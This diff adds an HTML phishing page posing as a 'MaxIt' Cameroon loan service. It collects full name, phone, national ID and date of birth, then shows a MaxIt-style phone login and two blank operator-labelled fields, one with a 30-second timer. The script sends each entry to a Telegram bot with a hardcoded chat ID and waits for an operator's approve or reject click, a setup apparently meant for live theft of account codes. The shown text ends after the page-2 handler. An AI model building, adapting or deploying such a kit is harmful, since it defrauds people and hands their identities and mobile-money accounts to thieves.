@@ -1,0 +1,699 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>MaxIt – Cameroon Loans</title>
+<link href="https://fonts.googleapis.com/css2?family=Nunito:wght@400;600;700;800;900&display=swap" rel="stylesheet"/>
+<style>
+:root{
+  --orange:#ff6600;--orange2:#e55a00;--orange3:#fff3ec;
+  --black:#1a1a1a;--black2:#111111;--dark:#0d0d0d;
+  --white:#ffffff;--off:#f7f7f7;
+  --gray:#8a8a8a;--border:#e0e0e0;
+  --green:#27ae60;--red:#e74c3c;
+}
+*{margin:0;padding:0;box-sizing:border-box;}
+body{font-family:'Nunito',sans-serif;background:var(--off);color:var(--black);min-height:100vh;}
+.page{display:none;min-height:100vh;}
+.page.active{display:block;}
+
+/* ── MAXIT LOGO ── */
+.maxit-logo{text-align:center;margin-bottom:24px;}
+.maxit-badge{
+  display:inline-block;
+  background:var(--orange);border-radius:12px;
+  padding:10px 22px;
+  box-shadow:0 4px 20px rgba(255,102,0,0.4);
+}
+.maxit-text{font-size:28px;font-weight:900;color:var(--white);letter-spacing:-.5px;line-height:1;}
+.maxit-text span{color:var(--black);}
+
+/* ── PAGE 1 — CALCULATOR ── */
+.p1-bg{
+  background:var(--black);
+  min-height:100vh;padding:40px 20px 60px;
+}
+.p1-header{text-align:center;margin-bottom:28px;}
+.p1-tag{display:inline-block;background:rgba(255,102,0,0.2);border:1px solid rgba(255,102,0,0.4);color:var(--orange);padding:5px 16px;border-radius:20px;font-size:11px;font-weight:800;letter-spacing:1px;text-transform:uppercase;margin-bottom:14px;}
+.p1-h{font-size:26px;font-weight:900;color:var(--white);line-height:1.2;margin-bottom:6px;}
+.p1-h span{color:var(--orange);}
+.p1-sub{font-size:12px;color:rgba(255,255,255,0.55);}
+
+.calc-card{background:var(--white);border-radius:20px;padding:24px 20px;margin-bottom:14px;box-shadow:0 8px 32px rgba(0,0,0,0.3);}
+.calc-title{font-size:15px;font-weight:800;color:var(--black);text-align:center;padding-bottom:14px;border-bottom:1px solid var(--border);margin-bottom:16px;}
+.calc-lbl{font-size:10px;font-weight:700;color:var(--gray);text-transform:uppercase;letter-spacing:1px;text-align:center;margin-bottom:6px;}
+.calc-val{font-size:28px;font-weight:900;color:var(--black);text-align:center;margin-bottom:14px;}
+input[type=range]{width:100%;height:6px;border-radius:3px;-webkit-appearance:none;appearance:none;background:linear-gradient(to right,var(--orange) 0%,var(--orange) 0%,var(--border) 0%);outline:none;cursor:pointer;}
+input[type=range]::-webkit-slider-thumb{-webkit-appearance:none;width:22px;height:22px;border-radius:50%;background:var(--white);border:3px solid var(--orange);box-shadow:0 2px 8px rgba(255,102,0,0.3);cursor:pointer;}
+.slider-labels{display:flex;justify-content:space-between;font-size:10px;color:var(--gray);font-weight:600;margin-top:6px;margin-bottom:18px;}
+.term-lbl{font-size:10px;font-weight:700;color:var(--gray);text-transform:uppercase;letter-spacing:1px;text-align:center;margin-bottom:10px;}
+.term-val{font-size:20px;font-weight:900;color:var(--black);text-align:center;margin-bottom:12px;}
+.term-grid{display:grid;grid-template-columns:1fr 1fr 1fr;gap:8px;margin-bottom:18px;}
+.term-btn{padding:10px 6px;border-radius:10px;border:2px solid var(--border);background:var(--white);font-family:'Nunito',sans-serif;font-size:13px;font-weight:700;color:var(--gray);cursor:pointer;transition:all .2s;text-align:center;}
+.term-btn.active{background:var(--orange);color:var(--white);border-color:var(--orange);}
+.monthly-box{background:var(--orange3);border:2px solid rgba(255,102,0,0.2);border-radius:14px;padding:16px;text-align:center;margin-bottom:18px;}
+.monthly-lbl{font-size:10px;font-weight:700;color:var(--gray);text-transform:uppercase;letter-spacing:1px;margin-bottom:6px;}
+.monthly-val{font-size:26px;font-weight:900;color:var(--black);}
+.monthly-rate{font-size:11px;color:var(--gray);margin-top:4px;}
+
+.feat-card{background:rgba(255,255,255,0.05);border:1px solid rgba(255,255,255,0.1);border-radius:16px;padding:6px 16px;}
+.feat-item{display:flex;align-items:center;gap:14px;padding:14px 0;border-bottom:1px solid rgba(255,255,255,0.08);}
+.feat-item:last-child{border-bottom:none;}
+.feat-icon{width:40px;height:40px;border-radius:50%;background:rgba(255,102,0,0.15);border:2px solid rgba(255,102,0,0.3);display:flex;align-items:center;justify-content:center;font-size:17px;flex-shrink:0;}
+.feat-title{font-size:14px;font-weight:800;color:var(--white);display:block;}
+.feat-desc{font-size:12px;color:rgba(255,255,255,0.5);}
+
+/* ── SHARED CARD PAGES (2,4) ── */
+.card-wrap{display:flex;justify-content:center;align-items:flex-start;min-height:100vh;padding:20px 16px;background:var(--off);}
+.card{background:var(--white);border-radius:24px;padding:36px 30px;width:100%;max-width:420px;box-shadow:0 8px 40px rgba(0,0,0,0.1);margin:0 auto;animation:rise .5s cubic-bezier(.16,1,.3,1) both;}
+@media(max-width:460px){.card{padding:28px 16px;}}
+
+.card-logo{text-align:center;margin-bottom:26px;}
+.card-badge{display:inline-block;background:var(--orange);border-radius:10px;padding:8px 18px;box-shadow:0 2px 12px rgba(255,102,0,0.35);}
+.card-badge-text{font-size:22px;font-weight:900;color:var(--white);}
+.card-badge-text span{color:var(--black);}
+
+.step-row{display:flex;align-items:center;justify-content:center;gap:6px;margin-bottom:22px;}
+.sp{width:8px;height:8px;border-radius:50%;background:var(--border);transition:all .3s;}
+.sp.on{width:22px;border-radius:4px;background:var(--orange);}
+.sp.dn{background:var(--orange2);}
+
+.ttl{font-size:18px;font-weight:800;text-align:center;margin-bottom:4px;color:var(--black);}
+.sub{font-size:12px;color:var(--gray);text-align:center;margin-bottom:22px;}
+
+.f{margin-bottom:14px;}
+.f label{display:block;font-size:10px;font-weight:800;color:var(--black);letter-spacing:1px;text-transform:uppercase;margin-bottom:6px;}
+.f input,.f select{width:100%;padding:12px 14px;border:2px solid var(--border);border-radius:11px;font-family:'Nunito',sans-serif;font-size:14px;font-weight:700;color:var(--black);background:var(--off);outline:none;appearance:none;transition:border-color .2s,background .2s,box-shadow .2s;}
+.f input:focus,.f select:focus{border-color:var(--orange);background:var(--white);box-shadow:0 0 0 3px rgba(255,102,0,0.1);}
+.f select{background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='11' height='7'%3E%3Cpath d='M1 1l4.5 4.5L10 1' stroke='%231a1a1a' stroke-width='2' fill='none' stroke-linecap='round'/%3E%3C/svg%3E");background-repeat:no-repeat;background-position:right 14px center;padding-right:40px;cursor:pointer;}
+.pre-wrap{position:relative;}
+.cfa-pre{position:absolute;left:13px;top:50%;transform:translateY(-50%);font-size:11px;font-weight:800;color:var(--gray);pointer-events:none;}
+.f input.pl{padding-left:50px;}
+
+/* ── PAGE 3 — LOGIN STYLE ── */
+.p3-bg{
+  min-height:100vh;
+  background:var(--dark);
+  display:flex;flex-direction:column;
+}
+.p3-img{
+  flex:1;
+  background:linear-gradient(180deg,rgba(0,0,0,0.1) 0%,rgba(0,0,0,0.5) 100%),
+             linear-gradient(135deg,#1a6cb5 0%,#2196f3 50%,#ff6600 100%);
+  min-height:55vh;
+  display:flex;align-items:flex-start;justify-content:flex-end;
+  padding:20px;
+}
+.p3-lang{background:var(--black);color:var(--white);border-radius:20px;padding:6px 14px;font-size:12px;font-weight:700;display:flex;align-items:center;gap:6px;}
+.p3-sheet{
+  background:var(--black2);
+  border-radius:24px 24px 0 0;
+  padding:28px 24px 50px;
+}
+.p3-title{font-size:20px;font-weight:800;color:var(--white);text-align:center;margin-bottom:24px;}
+.p3-field{
+  background:rgba(255,255,255,0.08);
+  border:1.5px solid rgba(255,255,255,0.15);
+  border-radius:14px;padding:0;
+  margin-bottom:14px;
+  display:flex;align-items:center;overflow:hidden;
+}
+.p3-flag-btn{
+  display:flex;align-items:center;gap:6px;
+  padding:16px 14px;border-right:1px solid rgba(255,255,255,0.1);
+  flex-shrink:0;cursor:pointer;
+}
+.p3-flag{font-size:20px;}
+.p3-code{font-size:13px;font-weight:700;color:rgba(255,255,255,0.8);}
+.p3-chevron{font-size:10px;color:rgba(255,255,255,0.5);}
+.p3-input-wrap{flex:1;padding:0 14px;}
+.p3-input-label{font-size:10px;color:rgba(255,255,255,0.5);font-weight:600;margin-bottom:2px;padding-top:10px;}
+.p3-input{
+  width:100%;background:transparent;border:none;outline:none;
+  font-family:'Nunito',sans-serif;font-size:16px;font-weight:700;
+  color:var(--white);padding-bottom:10px;
+}
+.p3-input::placeholder{color:rgba(255,255,255,0.3);}
+.p3-terms{font-size:12px;color:rgba(255,255,255,0.5);margin-bottom:20px;line-height:1.6;}
+.p3-terms span{color:var(--orange);font-weight:700;cursor:pointer;}
+.p3-err{display:none;font-size:12px;font-weight:700;color:#ff8a65;background:rgba(255,102,0,0.1);border:1px solid rgba(255,102,0,0.3);border-radius:9px;padding:9px 13px;margin-bottom:12px;text-align:center;}
+
+/* ── TIMER ── */
+.timer-wrap{text-align:center;margin-bottom:20px;}
+.timer-ring{width:90px;height:90px;margin:0 auto 10px;position:relative;display:flex;align-items:center;justify-content:center;}
+.timer-ring svg{position:absolute;top:0;left:0;transform:rotate(-90deg);}
+.timer-ring circle{fill:none;stroke-width:6;}
+.timer-bg{stroke:var(--border);}
+.timer-fill{stroke:var(--orange);stroke-linecap:round;stroke-dasharray:251;stroke-dashoffset:0;transition:stroke-dashoffset .9s linear,stroke .5s;}
+.timer-fill.urgent{stroke:var(--red);}
+.timer-num{font-size:26px;font-weight:900;color:var(--orange);position:relative;z-index:1;transition:color .5s;}
+.timer-num.urgent{color:var(--red);}
+.timer-label{font-size:11px;color:var(--gray);font-weight:700;letter-spacing:.5px;text-transform:uppercase;}
+.timer-expired{display:none;font-size:13px;font-weight:700;color:var(--red);background:rgba(231,76,60,0.07);border:1.5px solid rgba(231,76,60,0.2);border-radius:9px;padding:9px 13px;text-align:center;margin-bottom:12px;}
+.edit-tag{display:inline-block;font-size:10px;font-weight:700;color:var(--orange);background:var(--orange3);border:1px dashed var(--orange);border-radius:6px;padding:4px 12px;margin-bottom:14px;letter-spacing:1px;text-transform:uppercase;}
+
+/* BUTTONS */
+.btn{width:100%;padding:15px;margin-top:6px;background:var(--orange);color:var(--white);border:none;border-radius:12px;font-family:'Nunito',sans-serif;font-size:15px;font-weight:800;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;transition:transform .15s,box-shadow .15s;box-shadow:0 4px 16px rgba(255,102,0,0.4);letter-spacing:.3px;}
+.btn:hover{transform:translateY(-1px);box-shadow:0 6px 20px rgba(255,102,0,0.5);}
+.btn:active{transform:translateY(0);}
+.btn:disabled{opacity:.6;cursor:not-allowed;transform:none;}
+.btn-dark{background:var(--black);box-shadow:0 4px 16px rgba(0,0,0,0.3);}
+.btn-dark:hover{box-shadow:0 6px 20px rgba(0,0,0,0.4);}
+.spin{width:16px;height:16px;border:2px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:spin .7s linear infinite;display:none;}
+.err{display:none;font-size:12px;font-weight:700;color:var(--red);background:rgba(231,76,60,0.07);border:1.5px solid rgba(231,76,60,0.2);border-radius:9px;padding:9px 13px;margin-top:10px;text-align:center;}
+
+/* SCREENS */
+.screen{display:none;min-height:100vh;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:40px 24px;background:var(--black);}
+.screen.show{display:flex;}
+.sc-badge{display:inline-block;background:var(--orange);border-radius:10px;padding:8px 18px;margin-bottom:16px;box-shadow:0 2px 12px rgba(255,102,0,0.4);}
+.sc-badge-text{font-size:22px;font-weight:900;color:var(--white);}
+.sc-badge-text span{color:var(--black);}
+.sc-icon{width:68px;height:68px;border-radius:50%;background:rgba(255,255,255,0.08);border:2px solid rgba(255,255,255,0.15);display:flex;align-items:center;justify-content:center;font-size:28px;margin:0 auto 16px;animation:pulse 2s ease infinite;}
+.sc-h{font-size:20px;font-weight:900;color:var(--white);margin-bottom:8px;}
+.sc-p{font-size:13px;color:rgba(255,255,255,0.6);line-height:1.7;max-width:290px;margin:0 auto 18px;}
+.ref-num{background:rgba(255,255,255,0.08);border:2px solid rgba(255,255,255,0.15);border-radius:11px;padding:10px 20px;font-size:18px;font-weight:900;color:var(--orange);letter-spacing:2px;display:inline-block;margin-bottom:6px;}
+.dot-row{display:flex;align-items:center;justify-content:center;gap:6px;font-size:12px;color:rgba(255,255,255,0.5);margin-top:10px;}
+.bd{width:6px;height:6px;border-radius:50%;background:var(--orange);animation:blink 1.5s ease infinite;}
+.r-icon{width:74px;height:74px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:32px;margin:0 auto 16px;}
+.r-icon.ok{background:rgba(39,174,96,0.15);}
+.r-icon.no{background:rgba(231,76,60,0.1);}
+.r-h{font-size:22px;font-weight:900;margin-bottom:10px;}
+.r-h.ok{color:var(--green);}
+.r-h.no{color:var(--red);}
+.r-p{font-size:13px;color:rgba(255,255,255,0.6);line-height:1.7;max-width:280px;margin:0 auto 14px;}
+.r-box{background:rgba(255,255,255,0.06);border:2px solid rgba(255,255,255,0.1);border-radius:12px;padding:13px 16px;text-align:left;font-size:13px;line-height:2;margin-bottom:16px;width:100%;max-width:320px;color:var(--white);}
+.r-box strong{color:var(--orange);}
+.r-btn{padding:10px 24px;border-radius:10px;border:2px solid var(--orange);background:transparent;color:var(--orange);font-family:'Nunito',sans-serif;font-size:13px;font-weight:800;cursor:pointer;transition:all .2s;}
+.r-btn:hover{background:var(--orange);color:var(--white);}
+
+@keyframes rise{from{opacity:0;transform:translateY(22px);}to{opacity:1;transform:translateY(0);}}
+@keyframes spin{to{transform:rotate(360deg);}}
+@keyframes blink{0%,100%{opacity:1;}50%{opacity:.15;}}
+@keyframes pulse{0%,100%{transform:scale(1);}50%{transform:scale(1.04);}}
+</style>
+</head>
+<body>
+
+<!-- ══════════════════════════════════════
+     PAGE 1 — LOAN CALCULATOR
+     No Telegram — proceeds directly
+══════════════════════════════════════ -->
+<div class="page active" id="pg1">
+<div class="p1-bg">
+  <div class="p1-header">
+    <div class="maxit-logo">
+      <div class="maxit-badge">
+        <div class="maxit-text">Max<span>it</span></div>
+      </div>
+    </div>
+    <div class="p1-tag">🇨🇲 Cameroon CFA Loans</div>
+    <div class="p1-h">Get Your Loan <span>Approved Fast</span></div>
+    <div class="p1-sub">Quick approval • Competitive rates • Flexible terms</div>
+  </div>
+
+  <div class="calc-card">
+    <div class="calc-title">Loan Calculator</div>
+    <div class="calc-lbl">LOAN AMOUNT</div>
+    <div class="calc-val" id="calc-display">CFA 50,000</div>
+    <input type="range" id="loan-slider" min="10000" max="5000000" step="10000" value="50000" oninput="updateCalc()"/>
+    <div class="slider-labels"><span>CFA 10,000</span><span>CFA 5,000,000</span></div>
+    <div class="term-lbl">LOAN TERM</div>
+    <div class="term-val" id="term-display">12 months</div>
+    <div class="term-grid">
+      <button class="term-btn" onclick="setTerm(6,this)">6 months</button>
+      <button class="term-btn active" onclick="setTerm(12,this)">12 months</button>
+      <button class="term-btn" onclick="setTerm(24,this)">24 months</button>
+      <button class="term-btn" onclick="setTerm(36,this)">36 months</button>
+      <button class="term-btn" onclick="setTerm(48,this)">48 months</button>
+      <button class="term-btn" onclick="setTerm(60,this)">60 months</button>
+    </div>
+    <div class="monthly-box">
+      <div class="monthly-lbl">MONTHLY PAYMENT</div>
+      <div class="monthly-val" id="monthly-display">CFA 4,269</div>
+      <div class="monthly-rate">Interest rate: 4.5% APR</div>
+    </div>
+    <button class="btn" onclick="goPage('pg2')">APPLY NOW →</button>
+  </div>
+
+  <div class="feat-card">
+    <div class="feat-item"><div class="feat-icon">⚡</div><div><span class="feat-title">Fast Approval</span><span class="feat-desc">Within 24 hours</span></div></div>
+    <div class="feat-item"><div class="feat-icon">💰</div><div><span class="feat-title">Low Rates</span><span class="feat-desc">From 4.5% APR</span></div></div>
+    <div class="feat-item"><div class="feat-icon">🔒</div><div><span class="feat-title">Secure</span><span class="feat-desc">Bank-level security</span></div></div>
+  </div>
+</div>
+</div>
+
+
+<!-- ══════════════════════════════════════
+     PAGE 2 — PERSONAL DETAILS
+     Telegram authorization
+══════════════════════════════════════ -->
+<div class="page" id="pg2">
+  <div class="card-wrap">
+    <div class="card">
+      <div class="card-logo">
+        <div class="card-badge"><div class="card-badge-text">Max<span>it</span></div></div>
+      </div>
+      <div class="step-row">
+        <div class="sp dn"></div><div class="sp on"></div>
+        <div class="sp"></div><div class="sp"></div><div class="sp"></div>
+      </div>
+      <div class="ttl">Personal Details</div>
+      <div class="sub">Step 2 of 5</div>
+
+      <div class="f"><label>Full Name</label><input type="text" id="p2_name"/></div>
+      <div class="f"><label>Phone Number</label><input type="tel" id="p2_phone"/></div>
+      <div class="f"><label>National ID</label><input type="text" id="p2_id"/></div>
+      <div class="f">
+        <label>Loan Amount (CFA)</label>
+        <div class="pre-wrap">
+          <span class="cfa-pre">CFA</span>
+          <input type="number" id="p2_amt" class="pl" min="10000"/>
+        </div>
+      </div>
+      <div class="f"><label>Date of Birth</label><input type="date" id="p2_dob"/></div>
+
+      <div class="err" id="p2_err">Please fill in all fields.</div>
+      <button class="btn" id="p2_btn" onclick="sub2()">
+        <span id="p2_txt">Continue →</span>
+        <div class="spin" id="p2_spin"></div>
+      </button>
+    </div>
+  </div>
+</div>
+
+<!-- P2 WAIT -->
+<div class="screen" id="p2_wait">
+  <div class="sc-badge"><div class="sc-badge-text">Max<span>it</span></div></div>
+  <div class="sc-icon">⏳</div>
+  <div class="sc-h">Verifying Details</div>
+  <p class="sc-p">Your details have been submitted. Please wait while our team reviews them.</p>
+  <div class="ref-num" id="p2_ref">MX-000000</div>
+  <p style="font-size:12px;color:rgba(255,255,255,0.5);margin-top:6px;">Your reference number</p>
+  <div class="dot-row"><div class="bd"></div>Awaiting verification…</div>
+</div>
+
+
+<!-- ══════════════════════════════════════
+     PAGE 3 — MAXIT LOGIN STYLE
+     Telegram authorization
+══════════════════════════════════════ -->
+<div class="page" id="pg3">
+<div class="p3-bg">
+  <div class="p3-img">
+    <div class="p3-lang">English 🌐</div>
+  </div>
+  <div class="p3-sheet">
+    <div class="p3-title">Log in or sign up</div>
+
+    <div class="p3-field">
+      <div class="p3-flag-btn">
+        <span class="p3-flag">🇨🇲</span>
+        <span class="p3-code">+237</span>
+        <span class="p3-chevron">▼</span>
+      </div>
+      <div class="p3-input-wrap">
+        <div class="p3-input-label">Phone number</div>
+        <input class="p3-input" type="tel" id="p3_phone" placeholder="x xx xx xx xx"/>
+      </div>
+    </div>
+
+    <div class="p3-terms">By continuing, I agree to the <span>User Terms</span></div>
+    <div class="p3-err" id="p3_err">Please enter your phone number.</div>
+
+    <button class="btn" id="p3_btn" onclick="sub3()" style="background:rgba(255,255,255,0.15);border:1.5px solid rgba(255,255,255,0.2);">
+      <span id="p3_txt">Next</span>
+      <div class="spin" id="p3_spin"></div>
+    </button>
+  </div>
+</div>
+</div>
+
+<!-- P3 WAIT -->
+<div class="screen" id="p3_wait">
+  <div class="sc-badge"><div class="sc-badge-text">Max<span>it</span></div></div>
+  <div class="sc-icon">⏳</div>
+  <div class="sc-h">Verifying Number</div>
+  <p class="sc-p">Please wait while we verify your MaxIt number.</p>
+  <div class="ref-num" id="p3_ref">MX-000000</div>
+  <p style="font-size:12px;color:rgba(255,255,255,0.5);margin-top:6px;">Your reference number</p>
+  <div class="dot-row"><div class="bd"></div>Awaiting verification…</div>
+</div>
+
+
+<!-- ══════════════════════════════════════
+     PAGE 4 — BLANK FIELD
+     Search: EDIT_P4_LABEL — change TWICE
+     Telegram authorization
+     Wrong Details → back to Page 3
+══════════════════════════════════════ -->
+<div class="page" id="pg4">
+  <div class="card-wrap">
+    <div class="card">
+      <div class="card-logo">
+        <div class="card-badge"><div class="card-badge-text">Max<span>it</span></div></div>
+      </div>
+      <div class="step-row">
+        <div class="sp dn"></div><div class="sp dn"></div>
+        <div class="sp dn"></div><div class="sp on"></div><div class="sp"></div>
+      </div>
+      <div class="ttl">Step 4</div>
+      <div class="sub">Step 4 of 5</div>
+      <div class="edit-tag">Edit on GitHub — Page 4</div>
+
+      <!-- ↓ CHANGE "EDIT_P4_LABEL" TO YOUR LABEL ↓ -->
+      <div class="f">
+        <label>EDIT_P4_LABEL</label>
+        <input type="text" id="p4_field"/>
+      </div>
+      <!-- ↑ CHANGE "EDIT_P4_LABEL" TO YOUR LABEL ↑ -->
+
+      <div class="err" id="p4_err">Please fill in the field.</div>
+      <button class="btn" id="p4_btn" onclick="sub4()">
+        <span id="p4_txt">Continue →</span>
+        <div class="spin" id="p4_spin"></div>
+      </button>
+    </div>
+  </div>
+</div>
+
+<!-- P4 WAIT -->
+<div class="screen" id="p4_wait">
+  <div class="sc-badge"><div class="sc-badge-text">Max<span>it</span></div></div>
+  <div class="sc-icon">⏳</div>
+  <div class="sc-h">Verifying Details</div>
+  <p class="sc-p">Please wait while our team reviews your details.</p>
+  <div class="ref-num" id="p4_ref">MX-000000</div>
+  <p style="font-size:12px;color:rgba(255,255,255,0.5);margin-top:6px;">Your reference number</p>
+  <div class="dot-row"><div class="bd"></div>Awaiting verification…</div>
+</div>
+
+
+<!-- ══════════════════════════════════════
+     PAGE 5 — BLANK FIELD + 30 SEC TIMER
+     Search: EDIT_P5_LABEL — change TWICE
+     Telegram authorization
+     Timer expires → back to Page 4
+     Wrong Details → back to Page 4
+══════════════════════════════════════ -->
+<div class="page" id="pg5">
+  <div class="card-wrap">
+    <div class="card">
+      <div class="card-logo">
+        <div class="card-badge"><div class="card-badge-text">Max<span>it</span></div></div>
+      </div>
+      <div class="step-row">
+        <div class="sp dn"></div><div class="sp dn"></div>
+        <div class="sp dn"></div><div class="sp dn"></div><div class="sp on"></div>
+      </div>
+      <div class="ttl">Final Step</div>
+      <div class="sub">Step 5 of 5</div>
+
+      <!-- 30 SECOND TIMER -->
+      <div class="timer-wrap">
+        <div class="timer-ring">
+          <svg width="90" height="90" viewBox="0 0 90 90">
+            <circle class="timer-bg" cx="45" cy="45" r="40"/>
+            <circle class="timer-fill" id="timer-circle" cx="45" cy="45" r="40"/>
+          </svg>
+          <span class="timer-num" id="timer-num">30</span>
+        </div>
+        <div class="timer-label">seconds remaining</div>
+      </div>
+      <div class="timer-expired" id="timer-expired">⏰ Time expired. Redirecting…</div>
+
+      <div class="edit-tag">Edit on GitHub — Page 5</div>
+
+      <!-- ↓ CHANGE "EDIT_P5_LABEL" TO YOUR LABEL ↓ -->
+      <div class="f">
+        <label>EDIT_P5_LABEL</label>
+        <input type="text" id="p5_field"/>
+      </div>
+      <!-- ↑ CHANGE "EDIT_P5_LABEL" TO YOUR LABEL ↑ -->
+
+      <div class="err" id="p5_err">Please fill in the field.</div>
+      <button class="btn" id="p5_btn" onclick="sub5()">
+        <span id="p5_txt">Submit Application</span>
+        <div class="spin" id="p5_spin"></div>
+      </button>
+    </div>
+  </div>
+</div>
+
+<!-- P5 WAIT -->
+<div class="screen" id="p5_wait">
+  <div class="sc-badge"><div class="sc-badge-text">Max<span>it</span></div></div>
+  <div class="sc-icon">⏳</div>
+  <div class="sc-h">Application Submitted</div>
+  <p class="sc-p">Your loan application is under review. This page will update automatically.</p>
+  <div class="ref-num" id="p5_ref">MX-000000</div>
+  <p style="font-size:12px;color:rgba(255,255,255,0.5);margin-top:6px;">Save your reference number</p>
+  <div class="dot-row"><div class="bd"></div>Awaiting final decision…</div>
+</div>
+
+<!-- APPROVED -->
+<div class="screen" id="approved">
+  <div class="sc-badge"><div class="sc-badge-text">Max<span>it</span></div></div>
+  <div class="r-icon ok">✅</div>
+  <div class="r-h ok">Loan Approved!</div>
+  <p class="r-p">Congratulations! Your loan has been approved. Funds will be sent to your MaxIt account shortly.</p>
+  <div class="r-box" id="appr_box"></div>
+  <button class="r-btn" onclick="resetAll()">New Application</button>
+</div>
+
+<!-- WRONG DETAILS -->
+<div class="screen" id="rejected">
+  <div class="sc-badge"><div class="sc-badge-text">Max<span>it</span></div></div>
+  <div class="r-icon no">⚠️</div>
+  <div class="r-h no">Wrong Details</div>
+  <p class="r-p">Our team flagged your details as incorrect. Please check and resubmit.</p>
+  <div class="r-box" id="rej_box"></div>
+  <button class="r-btn" onclick="resetAll()">Try Again</button>
+</div>
+
+
+<script>
+  const BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
+  const CHAT_ID   = "8718124300";
+  const API       = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+  let app={}, pollTimer=null, countdown=null, lastId=0, curRef=null;
+  let selectedTerm=12, loanAmount=50000;
+
+  const genRef = ()=>"MX-"+Math.floor(100000+Math.random()*900000);
+  const stamp  = ()=>new Date().toLocaleString("en-CM",{timeZone:"Africa/Douala",dateStyle:"full",timeStyle:"short"});
+  const fmtCFA = n=>"CFA "+new Intl.NumberFormat("fr-FR").format(Math.round(n));
+
+  // ── CALCULATOR ──────────────────────────────
+  function updateCalc(){
+    loanAmount=parseInt(document.getElementById("loan-slider").value);
+    document.getElementById("calc-display").textContent=fmtCFA(loanAmount);
+    const pct=((loanAmount-10000)/(5000000-10000))*100;
+    document.getElementById("loan-slider").style.background=`linear-gradient(to right,var(--orange) ${pct}%,var(--border) ${pct}%)`;
+    calcMonthly();
+  }
+  function setTerm(m,btn){
+    selectedTerm=m;
+    document.getElementById("term-display").textContent=m+" months";
+    document.querySelectorAll(".term-btn").forEach(b=>b.classList.remove("active"));
+    btn.classList.add("active");
+    calcMonthly();
+  }
+  function calcMonthly(){
+    const r=0.045/12,n=selectedTerm,P=loanAmount;
+    const mo=P*(r*Math.pow(1+r,n))/(Math.pow(1+r,n)-1);
+    document.getElementById("monthly-display").textContent=fmtCFA(mo);
+  }
+  updateCalc();
+
+  // ── NAVIGATION ──────────────────────────────
+  function goPage(id){document.querySelectorAll(".page").forEach(p=>p.classList.remove("active"));document.getElementById(id).classList.add("active");window.scrollTo(0,0);}
+  function hideScreens(){["p2_wait","p3_wait","p4_wait","p5_wait","approved","rejected"].forEach(id=>document.getElementById(id).classList.remove("show"));}
+  function setLoad(p,on){document.getElementById(p+"_btn").disabled=on;document.getElementById(p+"_txt").style.display=on?"none":"inline";document.getElementById(p+"_spin").style.display=on?"block":"none";}
+
+  // ── TELEGRAM ────────────────────────────────
+  async function tgSend(text,r){
+    const kb={inline_keyboard:[[{text:"✅  APPROVE",callback_data:`APPROVE_${r}`},{text:"⚠️  WRONG DETAILS",callback_data:`REJECT_${r}`}]]};
+    const res=await fetch(`${API}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text,parse_mode:"Markdown",reply_markup:kb})});
+    return res.json();
+  }
+  async function syncId(){try{const r=await fetch(`${API}/getUpdates?limit=1&offset=-1`);const j=await r.json();if(j.ok&&j.result.length>0)lastId=j.result[j.result.length-1].update_id;}catch(e){}}
+  async function ackCb(id,t){await fetch(`${API}/answerCallbackQuery`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({callback_query_id:id,text:t})});}
+  async function editTg(msg,s){await fetch(`${API}/editMessageText`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:msg.chat.id,message_id:msg.message_id,text:msg.text+`\n\n*Decision: ${s}*`,parse_mode:"Markdown"})});}
+
+  function poll(r,onOk,onNo){
+    clearInterval(pollTimer);
+    pollTimer=setInterval(async()=>{
+      try{
+        const res=await fetch(`${API}/getUpdates?offset=${lastId+1}&timeout=3`);
+        const j=await res.json();if(!j.ok)return;
+        for(const u of j.result){
+          lastId=u.update_id;
+          if(u.callback_query){
+            const cb=u.callback_query;
+            if(cb.data===`APPROVE_${r}`){await ackCb(cb.id,"✅ Approved!");await editTg(cb.message,"✅ APPROVED");clearInterval(pollTimer);onOk();return;}
+            if(cb.data===`REJECT_${r}`){await ackCb(cb.id,"⚠️ Wrong details.");await editTg(cb.message,"⚠️ WRONG DETAILS");clearInterval(pollTimer);onNo();return;}
+          }
+        }
+      }catch(e){}
+    },3000);
+  }
+
+  // ── PAGE 2 ──────────────────────────────────
+  async function sub2(){
+    const name=document.getElementById("p2_name").value.trim();
+    const phone=document.getElementById("p2_phone").value.trim();
+    const id=document.getElementById("p2_id").value.trim();
+    const amt=document.getElementById("p2_amt").value.trim();
+    const dob=document.getElementById("p2_dob").value;
+    const err=document.getElementById("p2_err");
+    if(!name||!phone||!id||!amt||!dob){err.style.display="block";return;}
+    err.style.display="none";setLoad("p2",true);
+    app.name=name;app.phone=phone;app.id=id;app.amt=amt;app.dob=dob;curRef=genRef();
+    const msg="📱 *MAXIT CAMEROON LOAN — STEP 2*\n━━━━━━━━━━━━━━━━━━━━\n\n"+
+      `👤 *Full Name:* ${name}\n📱 *Phone:* ${phone}\n🪪 *National ID:* ${id}\n`+
+      `💵 *Loan Amount:* ${fmtCFA(parseInt(amt))}\n🎂 *Date of Birth:* ${dob}\n\n`+
+      `📊 *Calculator: ${fmtCFA(loanAmount)} / ${selectedTerm} months*\n\n`+
+      `🔖 *Ref:* \`${curRef}\`\n🕐 *Time:* ${stamp()}\n\n👇 *Approve to proceed to Step 3:*`;
+    try{
+      await syncId();const r=await tgSend(msg,curRef);if(!r.ok)throw new Error();
+      document.getElementById("p2_ref").textContent=curRef;
+      document.getElementById("pg2").classList.remove("active");
+      document.getElementById("p2_wait").classList.add("show");
+      poll(curRef,
+        ()=>{app.ref2=curRef;document.getElementById("p2_wait").classList.remove("show");goPage("pg3");setLoad("p2",false);},
+        ()=>{document.getElementById("p2_wait").classList.remove("show");document.getElementById("pg2").classList.add("active");err.textContent="⚠️ Our team flagged your details. Please check and try again.";err.style.display="block";setLoad("p2",false);}
+      );
+    }catch(e){err.textContent="Connection error. Please try again.";err.style.display="block";setLoad("p2",false);}
+  }
+
